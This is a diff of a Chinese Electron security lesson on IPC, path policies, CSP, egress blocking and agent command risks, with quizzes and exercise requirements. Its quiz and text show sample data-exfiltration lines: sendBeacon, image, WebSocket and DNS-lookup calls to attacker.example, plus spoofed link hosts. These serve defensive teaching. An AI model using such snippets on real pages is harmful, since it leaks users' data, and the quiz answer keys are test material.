+更大的文件要分块传。光分块不够：主进程读磁盘比页面处理快得多，一口气发完，数据会全堆在页面的消息队列里。让页面来要，要一块读一块：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/examples/stream-file.mjs" region="send"
+```
+
+```bash
+node lessons/stage-5/5-16-electron-ipc/examples/stream-file.mjs
+```
+
+```text title="运行输出"
+读完整份：页面收到 48 块
+  主进程：文件已关闭
+第 3 块之后取消：页面收到 3 块
+  主进程：文件已关闭
+```
+
+示例用 Node 自带的 `MessageChannel` 代替，不用开窗口。`MessageChannelMain` 只讲做法。换成 Electron 的 `MessagePortMain` 有两处不同：收到的是事件对象，数据在 `event.data` 里；要先调用一次 `port.start()`。这里没有配套的窗口示例，选做题里可以自己接。收尾只写在 `close` 里，取消、读完、页面刷新都会走到它，文件不会一直开着。参见 [消息端口](https://www.electronjs.org/docs/latest/tutorial/message-ports)。
+
+### 主进程一忙，所有窗口都没反应
+
+主进程只有一个事件循环，窗口的拖动、菜单、所有 IPC 都要经过它。在这里做一次几百毫秒的计算，整个应用就停几百毫秒，页面里的动画再流畅也没用。
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/examples/heavy-work.mjs" region="compare"
+```
+
+```bash
+node lessons/stage-5/5-16-electron-ipc/examples/heavy-work.mjs
+```
+
+```text title="运行输出（数字取决于机器）"
+放在主进程里算，最长停顿 624 毫秒
+放到另一个进程算，最长停顿 22 毫秒
+```
+
+耗时的计算放进另一个进程，道理和 [2.17](/stage-2/2-17-workers-processes/) 一样。Electron 里用 `utilityProcess.fork`，它和 `child_process.fork` 相似，还能直接和页面用消息端口通信。上面的示例用 `child_process`，`utilityProcess` 只在这里讲，没有配套示例。读写文件本身用 `node:fs/promises`，不要用 `readFileSync` 这类同步方法。
+
+### 运行命令，路径策略管不住
+
+Agent 还想跑本机命令：装依赖、跑测试、执行 git。看上去把工作目录设成授权的文件夹就行，实际不行：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/examples/run-command.mjs" region="compare"
+```
+
+```bash
+node lessons/stage-5/5-16-electron-ipc/examples/run-command.mjs
+```
+
+```text title="运行输出"
+readText： PATH_REJECTED
+在授权目录里启动的命令：读到了 机密
+```
+
+路径策略是主进程里的一个函数，只在你调用它的时候起作用。启动的命令是另一个进程，直接找操作系统要文件，权限和当前用户一样大。所以本课的 `platform` 没有提供执行命令的方法。真要提供，至少做到四点：
+
+- 不接受一整行命令，只接受名单里的程序和一个个参数，不经过 shell。[2.17](/stage-2/2-17-workers-processes/) 写过这样的执行器。
+- 每次执行前由主进程用 `dialog.showMessageBox` 问用户，框里显示完整的命令。页面里的确认按钮不算，脚本也能点。[8.20](/stage-8/8-20-workbench-desktop/) 会把这一步做完整。
+- 限制时间和输出大小，能随时停掉。
+- 命令来自不可信的内容时，放进容器或系统沙盒里跑，由操作系统来限制它能碰什么。
+
+### 页面从哪里来，能到哪里去
+
+很多教程用 `loadFile` 打开本地页面，地址是 `file://` 开头。在 Electron 里，`file://` 页面能比普通网页碰到更多本机文件，而且所有本地文件的来源都一样，没法用来源认出「自己的页面」。[安全指南](https://www.electronjs.org/docs/latest/tutorial/security) 第 18 条建议改用自定义协议。本课登记了 `app:`，由主进程应答每个请求：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/page-protocol.mjs" region="handler"
+```
+
+协议要在应用就绪之前声明成 `standard`，页面才有自己的来源：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/main.mjs" region="scheme"
+```
+
+响应头里带着**内容安全策略**（CSP）。它告诉浏览器这个页面能从哪里加载东西。`default-src 'none'` 先全部禁止，再逐项放开。`script-src 'self'` 让混进 HTML 的内联脚本不能运行。
+
+CSP 顺带挡住了大部分外发，因为加载一张图片也能把数据写在地址里带走。放宽任何一条都会多一个出口：`img-src *` 就够用了。但它管的是「加载资源」，不是「联网」：
+
+| 通道 | CSP 管不管 | 本课怎么关 |
+| --- | --- | --- |
+| `fetch`、`WebSocket`、`sendBeacon`、`<a ping>` | `connect-src` | 没有写，沿用 `default-src 'none'` |
+| 图片、样式、字体、媒体、`iframe` | 各自的指令 | 只放行 `'self'`，其余沿用 `default-src` |
+| `<link rel="prefetch">` | `default-src` | `'none'` |
+| 表单提交 | `form-action`，不沿用 `default-src` | 单独写 `'none'` |
+| 页面跳转、`window.open` | 不管 | 在主进程里拦 |
+| WebRTC | 规范有 `webrtc` 指令，Chromium 不认识 | 在主进程里关 |
+| `<link rel="dns-prefetch">` | Chromium 里不管 | 域名解析规则 |
+
+前四行见 [CSP 规范](https://www.w3.org/TR/CSP3/)。后两行容易忘。WebRTC 是浏览器里的音视频通话功能，页面不用申请权限就能建立数据连接，连接参数里可以塞进任意内容。`dns-prefetch` 不发请求，但会去查 `650.attacker.example` 这样的域名，数据就在域名里。
+
+### 关掉网络出口
+
+工作台页面不需要直接联网，所有本机操作都走 IPC。那就把它的出口关掉：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/network.mjs" region="close"
+```
+
+两项缺一不可。只有第一项，[文档](https://www.electronjs.org/docs/latest/api/web-contents#contentssetwebrtciphandlingpolicypolicy) 写明 WebRTC 会改用 TCP，数据照样能经过中继出去。只有第二项，UDP 不经过代理。另外几种常见的办法都不管用：`setWebRTCIPHandlingPolicy` 的其他三档只决定暴露哪些本机地址；权限处理函数收不到「建立数据连接」这种申请；在预加载里删掉 `RTCPeerConnection`，脚本新建一个空白的 `iframe` 又能拿到。
+
+域名查询要用另一个开关，它对整个应用生效：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/main.mjs" region="resolver"
+```
+
+页面确实要直接连一台服务器时，三处一起放开这一台：`connect-src`，`proxyBypassRules`，以及解析规则里的 `EXCLUDE`。主进程自己访问网络，要看走哪条路：
+
+| 主进程的写法 | 要放开什么 |
+| --- | --- |
+| Node 自带的 `fetch` | 不用。它不经过 Chromium |
+| Electron 的 `net.fetch` | `proxyBypassRules` 和 `EXCLUDE` 都要。它固定用默认会话，和本课的窗口是同一个，也走那个连不通的代理 |
+| `session.fromPartition('agent').fetch` | 只要 `EXCLUDE`。代理只设在默认会话上，解析规则对整个应用生效 |
+
+想让主进程能连、页面不能连，用第一种或第三种。macOS 上，Electron 自带的 `autoUpdater` 检查更新时不受影响：请求由系统的网络组件发出，不经过这里的代理和解析规则。之后的下载、Windows 和 `electron-updater` 未确认，打包之后要实际更新一次。
+
+出口仍然没有堵死：
+
+- 名单里的外链会带着整个地址交给系统浏览器，页面不用等用户点击就能触发。名单里不要放能收集访问参数的域名。
+- 放开给 Agent 服务的那台主机，本身就是一个出口。
+- 这几个开关依赖浏览器内部的行为。升级 Electron 之后，重新跑一遍 `examples/injected`。
+
+所以不要把安全押在「发不出去」上。页面里不该出现它不需要的秘密，能拿到什么由主进程的名单决定，这才是真正的闸。
+
+### 跳转、新窗口和权限
+
+还有三件事默认是放行的：
+
+- **跳转。** 工作台不会离开自己的页面，`will-frame-navigate` 里全部拦下。它不管地址里 `#` 后面的变化和 `history.pushState`，前端路由不受影响。
+- **新窗口和外链。** `window.open` 和 `target="_blank"` 默认会开出新窗口。一律拒绝，只把名单里的 `https` 地址交给系统浏览器。`shell.openExternal` 不能什么都收：它会按系统的关联去打开，`file:`、`smb:` 这类地址可能启动本机的程序。
+- **权限申请。** 网页要用摄像头、位置、通知时，浏览器会问用户。Electron 不问，没有设处理函数就直接批准。查询和申请是两个处理函数，都要写。
+
+### platform 不认识业务
+
+5.1 给 `platform` 立过一条规矩：它不知道存的是什么。前面所有代码里都没有出现「制度」：
+
+```ts file="../../../../lessons/stage-5/5-16-electron-ipc/solution/src/platform.ts" lines="1-14"
+```
+
+哪份制度、哪个版本、放在文件夹的什么位置，写在应用这一层。`readPolicy` 先查登记表，再用通用的 `readText` 去读：
+
+```ts file="../../../../lessons/stage-5/5-16-electron-ipc/solution/src/policyDesk.ts" region="catalog"
+```
+
+```ts file="../../../../lessons/stage-5/5-16-electron-ipc/solution/src/policyDesk.ts" region="desk"
+```
+
+两层各管各的。登记表写错了，最多读不到文件，出不了授权目录，因为检查在主进程里，不看是谁拼出来的路径。反过来，以后加「合同」「发票」，主进程一行都不用改。网页版没有主进程，照着同一个 `Platform` 接口另写一份实现，`policyDesk.ts` 不用动。
+
+蓝图里 `platform` 还管本机存储和通知。`app:` 声明成 `standard` 之后，页面可以照常用 `localStorage` 存草稿。通知要用时，在主进程加一个频道，同样只收标题和正文两个字符串。
+
+接上 Agent 之前还缺两样：列出文件夹内容的方法，不然 Agent 不知道里面有什么；保存时检查文件有没有被别人改过，做法是读取时一并返回修改时间，保存时带回来比较。本课没有实现，所以确认框开着时别的程序改过或新建了同一个文件，点「写入」会直接盖掉它。
+
+### 令牌不要经过页面
+
+桌面版要登录 Agent 服务，令牌放哪？（这一节只讲做法，没有配套示例。）放进 `localStorage`，混进页面的脚本一行就能读走。放在主进程：
+
+- 用 `safeStorage.encryptStringAsync` 加密之后再写文件。密钥由系统的钥匙串保管，拷走这个文件解不开。Linux 上没有密钥服务时会退回 `basic_text`，相当于没有加密，先用 `getSelectedStorageBackend` 查一下，见 [safeStorage 文档](https://www.electronjs.org/docs/latest/api/safe-storage)。
+- 请求由主进程发出并带上令牌，页面只知道「已登录」和用户名。
+- 不要提供「读出令牌」的方法，哪怕只在调试时用。
+
+### 每道防线挡什么，挡不住什么
+
+| 防线 | 挡住 | 挡不住 |
+| --- | --- | --- |
+| CSP | 没打算加载的脚本，`fetch`、图片这类外发 | 已经打包进来的恶意依赖，WebRTC，域名查询 |
+| 关网络出口 | WebRTC、域名查询 | 名单里的外链，放行的那台服务器 |
+| 上下文隔离、沙箱 | 页面直接用 Node，直接碰系统 | 通过你给的方法做的事 |
+| 预加载只给五个方法 | 调用别的频道 | 正常调用这五个方法 |
+| 核对发送方 | 别的窗口、子框架、外站 | 自己页面里的脚本 |
+| 路径策略 | 走出授权目录，碰以点开头的文件 | 读走授权目录里的普通文件 |
+| 写入前确认 | 用户不知情的改动 | 用户没看清就点了同意 |
+
+没有哪一行能单独顶住，所以要叠起来。最后一行尤其靠不住：以后会被执行的文件，名字可以很普通。删除和批量修改要单独确认，写之前留一份旧版本，改坏了还能找回来。
+
+发布时还有一组编译开关（fuses），用来关掉打包后的程序里用不到的能力，例如把它当成普通 Node 来运行。这一步在打包时做，[5.17](/stage-5/5-17-electron-packaging/) 接着讲打包和分发。
+
+## 动手写
+
+起始代码里，界面、示例资料、页面协议、关网络出口和主进程的装配都写好了，窗口选项是「从旧教程抄来的」那一套。13 条要求都不满足。
+
+<Command step={1} title="开始练习" command="pnpm lesson start 5.16" />
+
+### 第 1 步　路径策略
+
+改 `workspace/5.16/desktop/folder-policy.mjs`，从上到下整个换掉。开头是要用的模块：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="imports"
+```
+
+先只看文字。规定好页面能用的写法，不符合的在碰磁盘之前就拒绝。`foldName` 先转小写再转大写，是因为有的字母只转一次折不到一起：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="segments"
+```
+
+再看磁盘。`realPathOf` 一层一层往上找，直到找到存在的目录：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="real-path"
+```
+
+解开之后判断还在不在里面。`relative` 算出从 `root` 走到 `target` 要经过哪些名字，第一段是 `..` 就说明出去了。`..` 也以点开头，和隐藏文件一起被拦下。Windows 上两个路径在不同的盘，`relative` 会返回绝对路径，所以还要查 `isAbsolute`：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="inside"
+```
+
+再写一个函数，取出目录在磁盘上的身份：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="identity"
+```
+
+最后把它们接起来。`grant` 里也要 `realpath`：用户选中的可能就是一个快捷方式，不先解开，后面每个文件都会被判成「在外面」。
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/folder-policy.mjs" region="policy"
+```
+
+运行 `pnpm lesson test 5.16`，应满足 **4 条**。
+
+### 第 2 步　读写文件，登记频道
+
+改 `workspace/5.16/desktop/files.mjs`。把开头的导入换成下面这几行，`MAX_BYTES` 留着：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="imports"
+```
+
+替换 `createFiles` 里的 `readText`，同时删掉函数开头的 `void policy;` 和 `void confirmWrite;`。先用 `stat` 看大小再打开，太大的文件一个字节也不读。解码时用 `fatal: true`，遇到图片这类不是文本的文件会报错。不加它会得到一堆 `�`，用户看不懂，再保存回去原文件就毁了：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="read"
+```
+
+替换 `writeText`。确认框可能开很久，用户点完之后要重新定位一次：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="write"
+```
+
+文件末尾的 `displayPath` 换成下面这段，它决定确认框里显示什么：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="display"
+```
+
+再往下加三个函数。`openUnchanged` 打开之后再核对：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="open"
+```
+
+`replaceFile` 新建临时文件，核对它的位置，写完再替换：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="replace"
+```
+
+`assertNamesKept` 回读目录，核对落下来的名字：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/files.mjs" region="names"
+```
+
+再改 `workspace/5.16/desktop/ipc.mjs`。第一行加上 `import { PlatformError } from './platform-error.mjs';`，然后把 `registerPlatform` 的函数体换成下面两段。第一段是所有频道共用的入口，检查只写一遍，以后加频道不会漏：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/ipc.mjs" region="handle"
+```
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/ipc.mjs" region="channels"
+```
+
+文件末尾加上 `codeOf`：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/ipc.mjs" region="code-of"
+```
+
+运行 `pnpm lesson test 5.16`，应满足 **9 条**。
+
+### 第 3 步　预加载和窗口
+
+把 `workspace/5.16/desktop/preload.cjs` 整个换成「preload 交出具体的方法，不交出通道」一节里的代码。
+
+然后改 `workspace/5.16/desktop/window.mjs`。开头的 `CONTENT_SECURITY_POLICY` 现在什么都放行，换成：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/window.mjs" region="csp"
+```
+
+替换 `createWorkbenchWindow` 的函数体。三个安全选项的默认值就是对的，仍然写出来，后来的人改动它时会在代码评审里看见：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/window.mjs" region="window"
+```
+
+文件末尾加上判断外链的函数。先解析再比较，`https://docs.example.com.attacker.example` 和 `https://docs.example.com@attacker.example` 都骗不过它：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/window.mjs" region="link"
+```
+
+运行 `pnpm lesson test 5.16`，应满足 **11 条**。起始代码的 `main.mjs` 已经把这些接到了一起，读一遍，对照图 1：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/main.mjs" region="wire"
+```
+
+写入前的确认框也在这个文件里。默认按钮是「取消」，连按回车不会误同意：
+
+```js file="../../../../lessons/stage-5/5-16-electron-ipc/solution/desktop/main.mjs" region="confirm"
+```
+
+### 第 4 步　接到页面上
+
+这一步只给要求。改 `workspace/5.16/src/useDesk.ts` 里的 `useDesk`，让它返回真正的 `Desk`：
+
+```ts file="../../../../lessons/stage-5/5-16-electron-ipc/solution/src/useDesk.ts" region="desk"
+```
+
+| 方法 | 要做到 |
+| --- | --- |
+| `pickFolder` | 选好之后换成新文件夹，清掉旧原文，把旧文件夹的授权交还给主进程。取消时保持原样 |
+| `forgetFolder` | 页面立刻清空，再通知主进程 |
+| `readPolicy` | 重新读取时先清掉旧原文，失败时在 `status` 里说明原因 |
+| `saveNote` | 成功和失败的原因都写进 `noteStatus`，不影响正在读取或已经显示的原文 |
+
+另外要订阅 `platform.onFoldersRevoked`，收到之后清空文件夹和原文，组件卸载时取消订阅。
+
+可以直接用的有：`platform.ts` 的 `settle` 把通信异常变成 `IPC_FAILED`，`messages.ts` 的 `messageOf` 把错误码换成给用户看的话，`policyDesk.ts` 的 `createPolicyDesk` 提供 `readPolicy` 和 `saveNote`。
+
+难点在晚到的结果。读取还没回来，用户换了文件夹，或者在系统菜单里撤销了授权，这时旧结果到了，不能再显示。5.1 用「第几次打开」来判断迟到的响应，这里是同一个问题。运行 `pnpm lesson test 5.16`，应满足 **13 条**。
+
+装了 Electron 运行时的话，运行 `pnpm lesson demo 5.16 --mine` 看自己的版本：选文件夹、读原文、存记录、从系统菜单撤销。
 
 ## 常见错误
 
-- **文件已经改了，页面仍显示同一段文字。** 读取器内返回了写死的文字。应从本次登记的临时文件读 UTF-8，每次调用都以读取结果为准。
-- **传一个路径也能拿到内容。** 读取器把 IPC 参数用于拼接文件名。把参数当成业务 ID 来比较，只有已登记 ID 才能触发固定路径的读取。
-- **提示里出现了绝对路径。** 把文件异常对象里的消息交给了页面。读取异常归一为 `READ_FAILED`，界面用固定提示解释失败。
-- **顶层页面与同窗口子框架都能请求。** 只核对了 `event.sender`。同时核对 `senderFrame` 是否为目标窗口的主框架和它的完整 URL。
-- **页面可以指定任意 IPC 通道。** 预加载暴露了通用调用函数。公开方法只接收文档 ID，并在其中固定 `policy:read` 通道。
-- **第二次请求失败时还显示第一次的原文。** 页面保留了已失效的结果。开始请求时清除旧结果，读取成功才重新显示原文。
+### 授权的是「差旅资料」，旁边「差旅资料-旧」里的文件也读到了
+
+用 `target.startsWith(root)` 判断在不在里面。改用 `path.relative` 算出中间经过的名字，看第一段是不是 `..`。
+
+### 路径里没有 ..，还是读到了授权目录外面的文件
+
+目录里有一个指向外面的符号链接，而检查只看了路径的文字。先用 `realpath` 解开，再判断解开之后的路径。要写的文件还不存在时，解开它的上一级目录。
+
+### 拦住了 .git，页面改 .husky/pre-commit，下一次提交照样执行
+
+用名单列出不能碰的目录，总有漏的，同一个名字还有别的写法。改成以点开头的一律拒绝，放行的写进允许名单，写入前让用户看着完整路径确认。
+
+### 文件夹改了名，保存成功，记录却进了一个新建的空文件夹
+
+授权只记了路径，`mkdir` 的 `recursive` 又把不存在的文件夹建了出来。授权时记下目录的设备号和 inode，用之前核对。
+
+### 提示里出现了完整的本机路径
+
+把文件异常的 `message` 交给了页面，或者让处理函数直接抛出。主进程写日志，页面只收错误码。
+
+### 程序崩溃之后，核对记录只剩半句
+
+保存时直接改写原文件。先在同一个目录写临时文件，写完整再改名，失败时删掉临时文件。
+
+### 确认框里显示的是 .txt，写出来的却是 .command
+
+路径里夹着文字方向控制符，后半截倒着显示。换行也能插进一段假的说明。在 `toSegments` 里拒绝控制字符、换行、方向控制符和看不见的字符，不要只在显示时处理。
+
+### 主窗口跳到外站之后，外站也能读授权目录
+
+处理函数只核对了 `event.sender`。同一个窗口换了页面，`sender` 不变。还要核对 `senderFrame` 是主框架，并且 `origin` 是自己的页面。
+
+### 页面在控制台里能调用任何一个频道
+
+预加载交出了通用的 `invoke(channel, …)`。每个方法只对应一个写死的频道。推送的回调也不要把 `event` 传给页面。
+
+### 页面里能直接写 require，混进来的脚本也能
+
+为了省事打开了 `nodeIntegration`，关掉了上下文隔离和沙箱。把要用 Node 的代码挪到主进程，通过 `platform` 调用。
+
+### 脚本来源管住了，数据还是跟着一张图片发了出去
+
+内容安全策略里写了 `img-src *` 或 `connect-src https://*`。图片地址后面可以带任何数据，发出去就收不回来。每条指令只写页面真正要用的来源，再写上 `default-src 'none'`，漏掉的指令就按它算。
+
+### 地址前半截像自家文档的链接，也被系统浏览器打开了
+
+外链名单用 `startsWith` 比较。`https://docs.example.com.attacker.example` 也以 `https://docs.example.com` 开头。用 `URL` 解析，核对协议和完整的主机名。
+
+### 换了文件夹，过一会儿又冒出旧文件夹的原文
+
+旧的读取晚于换文件夹才返回，直接写进了状态。给每次读取一个票号，换文件夹、撤销和重新读取时都换号，结果回来时号对不上就丢掉。
 
 ## 自测题
 
 <Quiz
   type="single"
-  question="第一次做桌面版时，React 组件里直接导入了 Node 的文件模块。文件读取该迁到哪里？"
-  options={['主进程，由它根据登记 ID 读取', '渲染进程，等按钮点击后再动态导入', 'preload，把整个文件模块挂在 window 上', '用页面地址的路径部分决定文件位置']}
-  answer={1}
-  explanation="主进程承担本地文件操作，并根据登记的 ID 授权。动态导入不会给沙箱页面增加文件权限，把整个文件模块挂到 window 则会给页面太多权限。"
-/>
-
-<Quiz
-  type="single"
-  question="另一个框架与主页面属于同一个窗口。IPC 处理器只检查 event.sender 会遗漏什么？"
-  options={['页面是否已经渲染出最新版本', '文件系统是否支持 UTF-8', '调用是否来自这个窗口的主框架', 'Promise 是否完成异步结算']}
-  answer={3}
-  explanation="event.sender 标识 WebContents，同一个窗口内的框架共享它。应用需要检查 senderFrame，才能限定调用来自预期的主框架。"
-/>
-
-<Quiz
-  type="single"
-  question="有人把 documentId 传成一个本机路径。即便路径正好指向教学样本，主进程应怎样处理？"
-  options={['转成绝对路径后直接读取', '只读文件名以 .md 结尾的路径', '先读文件，再检查内容是不是差旅制度', '直接拒绝，只有登记的业务 ID 可触发读取']}
-  answer={4}
-  explanation="IPC 入参只接受业务 ID，主进程掌握固定文件路径。按文件扩展名过滤不能表达这个授权边界，先读再校验也已经触发了本地访问。"
-/>
-
-<Quiz
-  type="single"
-  question="调用已经通过文档 ID 检查，但临时文件不存在。React 应该收到什么？"
-  options={['Node 异常的完整消息和文件绝对路径', '表示本地读取失败的稳定错误码', '成功结果，其中的原文是一段空字符串', '表示窗口没有权限调用桥接的错误码']}
+  question="窗口用的是默认的安全选项。预加载里写了 invoke: (channel, ...args) => ipcRenderer.invoke(channel, ...args) 并交给页面。这有什么问题？"
+  options={[
+    '没有问题，contextIsolation 会拦下页面没有权限的频道，返回一个被拒绝的 Promise',
+    '页面能调用主进程登记过的任何频道，包括以后同事新加的',
+    'contextBridge 不能交出带剩余参数的函数，页面会收到空对象',
+    '只影响性能，每次调用都要多复制一次频道名和参数',
+  ]}
   answer={2}
-  explanation="ID 已经获准，所以这是读取失败。用 READ_FAILED 表示明确的业务结果，页面可以据此提示重试。空字符串仍是成功值，会把读不到和确实为空混在一起。"
+  explanation="上下文隔离只保证页面改不到预加载的变量，不知道哪个频道该给谁。通用的 invoke 把选择权交给了页面。第一项把隔离当成了权限检查。"
 />
 
 <Quiz
   type="single"
-  question="若 preload 把页面传入的通道名交给 ipcRenderer.invoke，会有什么影响？"
-  options={['页面可以通过该方法尝试调用其他通道', '只能改变日志中的名字，不能改变调用路径', '开启上下文隔离后，新增参数会自动被丢弃', 'IPC 会把通道名限制在 readPolicy 有权限的集合里']}
+  question="处理函数里只写了 if (event.sender !== window.webContents) 就拒绝。哪种请求会被漏掉？"
+  options={[
+    '另一个窗口里的页面发来的请求，例如显示外部网页的帮助窗口',
+    '应用还没有就绪时发来的请求',
+    '参数类型不正确的请求',
+    '同一个窗口跳到外站之后，外站发来的请求',
+  ]}
+  answer={4}
+  explanation="sender 代表窗口里的那一份 webContents，页面换了它还是同一个。另一个窗口的 sender 不同，已经被这一句拦住了。参数检查是另一件事。"
+/>
+
+<Quiz
+  type="single"
+  question="授权目录是 /资料/差旅，里面的「归档」是指向 /资料/工资 的符号链接。页面请求「归档/一月.md」。path.relative(root, path.join(root, '归档/一月.md')) 的结果是什么？"
+  options={[
+    '归档/一月.md，看不出有问题',
+    '../工资/一月.md，第一段是 ..，能直接判断出来',
+    '抛出异常，因为 relative 不接受符号链接',
+    '空字符串，表示和授权目录是同一个位置',
+  ]}
   answer={1}
-  explanation="invoke 使用它得到的通道名。上下文隔离不会自动按业务授权通道，通道应该由 preload 固定，接收侧还需要自己的调用方和数据校验。"
+  explanation="join 和 relative 只处理文字，不访问磁盘，不知道「归档」是链接。解开之后得到 /资料/工资/一月.md，再算 relative 才会出现 ..。"
 />
 
 <Quiz
   type="single"
-  question="main 的处理器已返回 { ok: false, code: 'UNKNOWN_DOCUMENT' }，页面里的 await 会怎样？"
-  options={['抛出异常，因为任何 ok 为假的对象都会被当作错误', '一直等待，直到再收到一条成功消息', '得到对象，界面用 ok 和 code 决定显示什么', '得到 undefined，因为 IPC 只支持成功返回']}
+  question="要保存的文件还不存在，realpath 抛出 ENOENT。下面哪种处理是对的？"
+  options={[
+    '文件不存在就没有链接可言，直接用拼出来的路径写',
+    '返回 NOT_FOUND，让用户先手动建好文件',
+    '确认它不是指向空处的链接，再解开最近的、存在的上级目录，接回剩下的名字后判断',
+    '先建一个空文件，再对它调用 realpath，不合格就删掉',
+  ]}
   answer={3}
-  explanation="处理器正常返回普通对象，invoke 正常完成。只有通信或处理器异常才走拒绝分支，业务拒绝由结果里的字段表达。"
+  explanation="上级目录可能是链接，目标也可能是一个指向空处的链接，直接写会写到外面。先建再检查的做法，检查之前文件就已经建到外面了。"
+/>
+
+<Quiz
+  type="single"
+  question="保存时先写临时文件，再改名换上去。为什么临时文件要放在目标文件的同一个目录，而不是系统的临时目录？"
+  options={[
+    '系统临时目录里的文件随时会被清掉，写到一半的内容可能丢失，也没法恢复',
+    '系统临时目录可能在另一个磁盘上，跨磁盘不能用改名一步换上去',
+    '放在授权目录里，页面才能看到保存进度',
+    '系统临时目录对主进程来说是只读的，写不进去',
+  ]}
+  answer={2}
+  explanation="改名在同一个文件系统里才是一步完成的，跨磁盘会报错，只能退回去复制，而复制到一半也会断。"
+/>
+
+<Quiz
+  type="single"
+  question="Agent 要执行 npm test。主进程把 cwd 设成授权目录，再启动命令。这个命令能读到授权目录外面的文件吗？"
+  options={[
+    '不能，cwd 限定了子进程能访问的范围',
+    '不能，路径策略会检查子进程打开的每一个文件',
+    '只有带 .. 的相对路径读不到，写绝对路径才可以',
+    '能，它是另一个进程，权限和当前用户一样',
+  ]}
+  answer={4}
+  explanation="cwd 只决定相对路径从哪里算起。路径策略是主进程里的函数，子进程不会调用它。要限制命令，得靠程序名单、用户确认，或者操作系统的沙盒。"
+/>
+
+<Quiz
+  type="single"
+  question="页面的内容安全策略是 default-src 'none'; script-src 'self'; form-action 'none'，没有做别的设置。混进来的脚本用哪种办法还能把数据带到外面？"
+  options={[
+    "navigator.sendBeacon('https://attacker.example', data)",
+    "new Image().src = 'https://attacker.example/?d=' + data",
+    '建立 RTCPeerConnection，把数据写进连接参数',
+    "new WebSocket('wss://attacker.example/' + data)",
+  ]}
+  answer={3}
+  explanation="sendBeacon 和 WebSocket 归 connect-src 管，图片归 img-src 管，没有写就沿用 default-src 'none'。WebRTC 不在这些指令里，Chromium 也不认识规范里的 webrtc 指令，要在主进程里关。"
+/>
+
+<Quiz
+  type="multi"
+  question="一段恶意脚本已经打包进了工作台的页面，按本课的设置，它还能做到哪些事？"
+  options={[
+    '读出用户已经授权的文件夹里的制度原文',
+    '用 fetch 把读到的内容发到攻击者的网站',
+    '反复请求写入，让系统一次次弹出确认框',
+    '用 require 加载 child_process 启动命令',
+  ]}
+  answer={[1, 3]}
+  explanation="platform 的方法对页面里的所有脚本一视同仁，读能直接读，写要等用户同意，但请求可以一直发。没有放开 connect-src，fetch 发不出去。页面里没有 require，沙箱里的渲染进程也启动不了命令。"
 />
 
 ## 练习
 
-判题不启动桌面窗口。文件测试使用独立的临时目录，IPC 测试直接检查处理器，页面测试在模拟 DOM 中触发按钮。要求如下：
+判题只用 Node，不启动 Electron，也不需要它的运行时。文件测试在课程目录的 `build/` 里建临时目录。`ipcMain`、`BrowserWindow` 和 `contextBridge` 用假对象代替，它们只记下你登记了什么、传了什么选项。内容安全策略按指令逐条解析，但不会真的执行。沙箱、CSP 和关网络出口真正生效的样子，用 `examples/injected` 在真实窗口里看。要求如下：
 
-1. 按登记的文档 ID 读取临时文件并返回引用版本
-2. 拒绝路径、未知文档和非字符串参数
-3. 文件不可读时只返回通用错误码
-4. 指定页面的主框架可通过固定通道读取制度
-5. 窗口、主框架或页面地址不匹配时拒绝 IPC
-6. 预加载仅暴露读制度能力且请求发送到固定通道
-7. 页面展示制度原文，拒绝后清除旧结果
+1. 授权目录里的文件按编号和相对路径能找到，还没创建的也行，另一次保存正好建出目录时也不误报
+2. 用 ..、绝对路径、盘符或指向外面的符号链接都走不出授权目录，旁边目录的名字再像也不算
+3. 以点开头的文件和目录默认都不碰，换大小写、换字符写法或经过链接也一样
+4. 没有授权过的编号读不到东西，撤销、目录改名或被换掉之后，原来的编号立即失效
+5. 交给页面的只有内容、编号和错误码，没有本机路径，太大的文件和外面文件的硬链接不读
+6. 保存前拿完整路径问过用户，同意之后目标变了就不写；先写临时文件再替换，保留权限，只读的不换；失败时原文件不变，也不留临时文件
+7. 确认框里看到的就是要写的文件：带换行、文字方向控制符、看不见的字符或设备名的路径不问就拒绝，超过 200 个字时省略中间并标明
+8. 只登记约定的四个频道，参数个数或类型不对时不碰磁盘
+9. 别的窗口、子框架和跳走之后的页面发来的请求一律拒绝
+10. 预加载只交出 platform 的五个方法，频道写死，不把 ipcRenderer 交给页面
+11. 窗口打开隔离和沙箱，内容安全策略不放宽；跳转、新窗口和权限申请都拦下，只有名单里的 https 链接交给系统浏览器
+12. 页面能选目录、读原文、存记录，换目录或撤销之后晚到的原文不再出现
+13. 撤销授权、取消选择、读取和保存失败时，页面留下的内容和提示都对得上
 
 <Command step={1} title="开始练习" command="pnpm lesson start 5.16" />
 
